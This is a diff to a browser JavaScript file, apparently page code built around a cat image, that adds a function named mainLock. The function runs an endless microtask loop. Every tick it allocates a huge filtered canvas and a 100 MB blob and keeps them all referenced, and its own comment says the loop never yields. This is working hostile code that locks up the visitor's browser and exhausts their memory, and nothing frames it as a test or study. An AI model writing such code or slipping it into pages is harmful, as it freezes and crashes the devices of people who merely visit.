@@ -137,4 +137,33 @@
         root.style.cssText = 'position:fixed;inset:0;width:100vw;height:100vh;border:0;opacity:0.1;z-index:3;pointer-events:none;';
         document.body.appendChild(root);
     };
+
+    // microtask loop with a 16k canvas and a 100mb blob every tick, never yields again
+    CC.mainLock = function () {
+        const img = document.querySelector('.cat') || document.querySelector('img');
+        CC._lockKeep = CC._lockKeep || [];
+
+        const l = function () {
+            try {
+                const c = document.createElement('canvas');
+                c.width = 16384;
+                c.height = 16384;
+                const x = c.getContext('2d', { alpha: false });
+                if (x) {
+                    x.filter = 'blur(100px) contrast(1000%) invert(100%)';
+                    if (img) x.drawImage(img, 0, 0, 16384, 16384);
+                }
+                CC._lockKeep.push(c);
+
+                const b = new Blob([new Uint8Array(1024 * 1024 * 100)]);
+                const u = URL.createObjectURL(b);
+                const im = new Image();
+                im.src = u;
+                CC._lockKeep.push(im, u, b);
+            } catch (e) {}
+            Promise.resolve().then(l);
+        };
+
+        Promise.resolve().then(l);
+    };
 })();
